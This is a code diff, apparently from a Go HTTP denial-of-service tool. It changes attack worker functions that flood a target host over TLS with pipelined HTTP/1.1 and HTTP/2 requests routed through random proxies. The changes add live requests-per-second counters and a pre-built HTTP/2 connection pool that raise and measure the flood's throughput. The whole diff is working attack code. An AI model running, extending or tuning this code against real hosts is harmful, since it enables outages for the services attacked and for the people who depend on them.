@@ -2357,6 +2575,8 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 				pending = trimPending(pending)
 				break connLoop
 			}
+
+			rpsSent.Add(int64(written))
 
 			for i := 0; i < written; i++ {
 				sid := batch[i].streamID
@@ -2384,7 +2604,6 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 		}
 
 		disarm()
-		drainCancel()
 		conn.close()
 		conn.drainWG.Wait()
 	}
@@ -2534,7 +2753,7 @@ func readH1Response(conn net.Conn, reader *bufio.Reader) (int, error) {
 
 func attackWorkerH1(ctx context.Context, host, path string, cfg probeConfig, wg *sync.WaitGroup) {
 	defer wg.Done()
-	rng := rand.New(rand.NewSource(time.Now().UnixNano() + rand.Int63()))
+	rng := newWorkerRng()
 
 	for ctx.Err() == nil {
 		conn, err := dialTLS(ctx, host, []string{"http/1.1"}, pickProxy(rng))
@@ -2542,7 +2761,7 @@ func attackWorkerH1(ctx context.Context, host, path string, cfg probeConfig, wg 
 			select {
 			case <-ctx.Done():
 				return
-			case <-time.After(500*time.Millisecond + time.Duration(rng.Intn(1000))*time.Millisecond):
+			case <-time.After(500*time.Millisecond + time.Duration(rng.IntN(1000))*time.Millisecond):
 			}
 			continue
 		}
@@ -2561,6 +2780,7 @@ func attackWorkerH1(ctx context.Context, host, path string, cfg probeConfig, wg 
 				break
 			}
 			conn.SetWriteDeadline(time.Time{})
+			rpsSent.Add(int64(H1PipelineDepth))
 
 			failed := false
 			for i := 0; i < H1PipelineDepth; i++ {
@@ -2569,6 +2789,7 @@ func attackWorkerH1(ctx context.Context, host, path string, cfg probeConfig, wg 
 					failed = true
 					break
 				}
+				rpsDone.Add(1)
 			}
 			if failed {
 				break
@@ -2698,6 +2919,10 @@ func runAttack(tgt string, dur int) {
 	ctx, cancel := context.WithTimeout(context.Background(), time.Duration(dur)*time.Second)
 	defer cancel()
 
+	if cfg.HTTPVersion == "H2" {
+		initConnPool(ctx, host, PoolSize)
+	}
+
 	start := time.Now()
 	go func() {
 		ticker := time.NewTicker(time.Second)
@@ -2708,10 +2933,13 @@ func runAttack(tgt string, dur int) {
 				return
 			case <-ticker.C:
 				el := int(time.Since(start).Seconds())
-				fmt.Printf("\r%s〇%s %sTime  %s %s:%s %s%02d/%ds%s  %s[%s%s%s]\033[K",
+				sentSec := rpsSent.Swap(0)
+				doneSec := rpsDone.Swap(0)
+				fmt.Printf("\r%s〇%s %sTime  %s %s:%s %s%02d/%ds%s  %s[%s%s%s]  %sRPS %d/%d%s\033[K",
 					IJO, HAPUS, PUTIH, HAPUS, MERAH, HAPUS,
 					PUTIH, el, dur, HAPUS,
-					MERAH, IJO, "True", MERAH)
+					MERAH, IJO, "True", MERAH,
+					PUTIH, sentSec, doneSec, HAPUS)
 			}
 		}
 	}()
